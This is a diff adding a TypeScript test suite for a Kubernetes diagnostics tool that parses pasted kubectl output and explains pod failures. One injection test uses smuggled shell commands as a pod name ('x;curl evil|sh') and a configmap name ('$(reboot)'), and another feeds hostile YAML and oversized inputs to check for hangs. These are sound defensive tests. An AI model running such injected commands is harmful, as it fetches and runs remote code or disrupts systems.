@@ -1,0 +1,158 @@
+import assert from 'node:assert/strict';
+import { test } from 'node:test';
+import { analyze, Masker, parse } from '../src/engine/index.ts';
+import { EVENTS_113, EVENTS_NEW, POD_JSON, POD_YAML } from './fixtures.ts';
+import { crashed, describePod, normal, ready, warn } from './helpers.ts';
+
+const ids = (t: string) => analyze(t).findings.map((f) => f.rule);
+const kinds = (t: string) => analyze(t).detected.map((d) => d.kind);
+
+test('YAML: reads two containers with different problems and quotes folded lines', () => {
+  const r = analyze(POD_YAML);
+  const oom = r.findings.find((f) => f.rule === 'oom-killed')!;
+  assert.equal(oom.container, 'worker');
+  assert.match(oom.explanation, /256Mi/);
+  assert.deepEqual(oom.evidence.map((e) => e.text.trim()), ['memory: 256Mi', 'terminated:', 'exitCode: 137', 'reason: OOMKilled']);
+  const image = r.findings.find((f) => f.rule === 'image-not-found')!;
+  assert.equal(image.container, 'sidecar');
+  assert.equal(image.evidence.filter((e) => /rpc error|failed to resolve|: not found'/.test(e.text)).length, 3);
+});
+
+test('JSON: pretty printed, on one line, and inside a List', () => {
+  assert.deepEqual(ids(POD_JSON), ['unschedulable-resources']);
+  assert.deepEqual(ids(JSON.stringify(JSON.parse(POD_JSON))), ['unschedulable-resources']);
+  const list = JSON.stringify({ apiVersion: 'v1', items: [JSON.parse(POD_JSON)], kind: 'List' }, null, 4);
+  assert.deepEqual(ids(list), ['unschedulable-resources']);
+});
+
+test('JSON log lines are logs, not Kubernetes objects', () => {
+  assert.deepEqual(kinds('{"level":"error","msg":"boom"}\n{"level":"info","msg":"bye"}'), ['logs']);
+});
+
+test('YAML that is not a pod is skipped and named', () => {
+  const r = analyze('apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\nspec:\n  replicas: 1\n');
+  assert.equal(r.findings.length, 0);
+  assert.match(r.detected[0].note!, /Deployment/);
+  assert.ok(r.askFor.length);
+});
+
+test('events as YAML objects', () => {
+  const t = `apiVersion: v1\nkind: Event\ninvolvedObject:\n  fieldPath: spec.containers{app}\n  kind: Pod\n  name: api-1\nmessage: 'Error: secret "db-login" not found'\nmetadata:\n  name: api-1.17\nreason: Failed\ntype: Warning\n`;
+  const f = analyze(t).findings[0];
+  assert.deepEqual([f.rule, f.pod, f.container], ['secret-missing', 'api-1', 'app']);
+});
+
+test('events table of kubectl 1.13 and older', () => {
+  const f = analyze(EVENTS_113).findings;
+  assert.deepEqual(f.map((x) => [x.rule, x.pod]), [['readiness-failed', 'cart-0']]);
+  assert.match(f[0].explanation, /404/);
+});
+
+test('events table with a namespace column and repeat counts, split by pod', () => {
+  const f = analyze(EVENTS_NEW).findings;
+  assert.deepEqual(f.map((x) => [x.rule, x.pod]).sort(), [['crash-loop-no-detail', 'cart-0'], ['unschedulable-taint', 'search-1']]);
+  assert.match(f.find((x) => x.pod === 'search-1')!.explanation, /Repair the node/);
+});
+
+test('events table whose column spacing was lost', () => {
+  const t = 'LAST SEEN TYPE REASON OBJECT MESSAGE\n9s Warning FailedScheduling pod/search-1 0/4 nodes are available: 4 Insufficient cpu.';
+  assert.deepEqual(ids(t), ['unschedulable-resources']);
+});
+
+test('describe with single spaces between columns', () => {
+  assert.deepEqual(ids('Events:\n  Type Reason Age From Message\n  Warning Failed 12s (x3 over 40s) kubelet Error: configmap "app" not found'), ['configmap-missing']);
+});
+
+test('old and new kubectl layouts give the same answer', () => {
+  for (const kubectl of ['old', 'new'] as const) {
+    const r = analyze(describePod({ kubectl, containers: [crashed(137, 'OOMKilled', { limit: '64Mi' })] }));
+    assert.deepEqual(r.findings.map((f) => f.rule), ['oom-killed']);
+    assert.deepEqual(r.pods[0].name, 'api-6d5f9c7b8-m2xkq');
+  }
+});
+
+test('several outputs in one paste, with prompts and fences', () => {
+  const t = [
+    '$ kubectl get pods -n shop', 'NAME                  READY   STATUS             RESTARTS   AGE', 'api-6d5f9c7b8-m2xkq   0/1     CrashLoopBackOff   5          7m', '',
+    'me@laptop ~ % kubectl describe pod api-6d5f9c7b8-m2xkq -n shop', describePod({ containers: [crashed(1)], events: [warn('BackOff', 'Back-off restarting failed container app in pod api')] }),
+    '```', '$ kubectl logs api-6d5f9c7b8-m2xkq --previous', 'starting', 'Error: connect ECONNREFUSED 10.96.12.4:5432', '```',
+  ].join('\n');
+  const r = analyze(t);
+  assert.deepEqual(r.detected.map((d) => d.kind), ['pod table', 'describe', 'logs']);
+  assert.deepEqual(r.pods.length, 1);
+  assert.deepEqual(r.findings.map((f) => f.rule), ['dependency-unreachable', 'exit-1']);
+});
+
+test('separate files are joined, and evidence names the file', () => {
+  const r = analyze([{ name: 'd.txt', text: describePod({ containers: [crashed(1)] }) }, { name: 'l.txt', text: 'ok\nEACCES: permission denied' }]);
+  const f = r.findings.find((x) => x.rule === 'permission-denied-in-log')!;
+  assert.deepEqual(f.evidence.map((e) => [e.source, e.line]).at(-1), ['l.txt', 2]);
+});
+
+test('probe output with line breaks stays inside the events', () => {
+  const t = describePod({ containers: [{}], events: [warn('Unhealthy', 'Readiness probe failed: checking'), 'line two: connection refused', normal('Pulled', 'Container image already present')] });
+  const r = analyze(t);
+  assert.deepEqual(r.detected.map((d) => d.kind), ['describe']);
+  assert.match(r.findings[0].explanation, /connection was refused/);
+});
+
+test('a termination message over several lines does not hide the exit code', () => {
+  const t = describePod({ containers: [crashed(1, 'Error', { last: { is: 'Terminated', reason: 'Error', message: 'Traceback:\nValueError: bad port\n  at main', code: 1 } })] });
+  assert.deepEqual(ids(t), ['exit-1']);
+});
+
+test('two pods are kept apart', () => {
+  const t = `${describePod({ name: 'a-1', containers: [crashed(127)] })}\n\n${describePod({ name: 'b-1', containers: [ready] })}`;
+  const r = analyze(t);
+  assert.deepEqual(r.findings.map((f) => [f.rule, f.pod]), [['exit-127', 'a-1']]);
+  assert.deepEqual(r.pods.map((p) => p.healthyNow), [false, true]);
+});
+
+test('Windows line ends and terminal colours', () => {
+  const t = describePod({ containers: [crashed(127)] }).replace('Error', '\u001b[31mError\u001b[0m').replace(/\n/g, '\r\n');
+  assert.deepEqual(ids(t), ['exit-127']);
+});
+
+test('no match: says so and asks for more', () => {
+  const r = analyze('hello world');
+  assert.equal(r.findings.length, 0);
+  assert.deepEqual(r.askFor.map((c) => c.run.split(' ').slice(0, 3).join(' ')), ['kubectl describe pod', 'kubectl get pod', 'kubectl get events']);
+  assert.equal(analyze('').findings.length, 0);
+});
+
+test('a healthy pod with an old crash is marked as an earlier problem', () => {
+  const r = analyze(describePod({ containers: [{ ...ready, last: { is: 'Terminated', reason: 'OOMKilled', code: 137 }, restarts: 1 }] }));
+  assert.equal(r.findings[0].rule, 'oom-killed');
+  assert.match(r.notes.join(' '), /running and ready now/);
+});
+
+test('names from the paste cannot inject into suggested commands', () => {
+  const t = describePod({ name: 'x;curl evil|sh', containers: [crashed(1)] }) + '\nError: configmap "$(reboot)" not found';
+  for (const f of analyze(t).findings) for (const c of [...f.next.map((n) => n.run), ...f.fixes.map((x) => x.body)]) assert.doesNotMatch(c, /evil|reboot/);
+});
+
+test('broken or hostile input does not throw or hang', () => {
+  const big = `${'a '.repeat(40)}\n`.repeat(20000);
+  const start = Date.now();
+  for (const t of [POD_YAML.slice(0, 700), POD_JSON.slice(0, 300), 'apiVersion: v1\nkind: Pod\nmetadata: [', 'kind: Pod\nmetadata:\n  a: &a [*a, *a]\n', '{\n"apiVersion": 1', big, `Normal ${' x'.repeat(20000)}`, `${' '.repeat(50000)}x`, `Warning  A${'1 '.repeat(20000)}`, 'a-'.repeat(30000), `image: ${'a.'.repeat(20000)}`]) {
+    assert.doesNotThrow(() => analyze(t));
+  }
+  assert.ok(Date.now() - start < 5000, `took ${Date.now() - start} ms`);
+  assert.ok(parse([{ name: 'x', text: big }]).lines.length > 1000);
+});
+
+test('kubectl logs -c in the paste ties the log to that container', () => {
+  const t = `${describePod({ containers: [crashed(1), { ...ready, name: 'proxy' }] })}\n$ kubectl logs api -c proxy\nError: upstream reset`;
+  const f = analyze(t).findings[0];
+  assert.equal(f.rule, 'exit-1');
+  assert.ok(!f.evidence.some((e) => /upstream/.test(e.text)));
+});
+
+test('masking and parsing stay fast on long odd lines', () => {
+  const start = Date.now();
+  for (const t of ['a-'.repeat(50000), 'a.'.repeat(50000), `image: ${'a-a.'.repeat(25000)}`, 'password'.repeat(8000), `kubectl ${'-n '.repeat(60)}zz`, `kubectl ${'-n x '.repeat(60)}zz`]) {
+    analyze(t);
+    new Masker(t).mask(t);
+  }
+  assert.ok(Date.now() - start < 3000, `took ${Date.now() - start} ms`);
+});
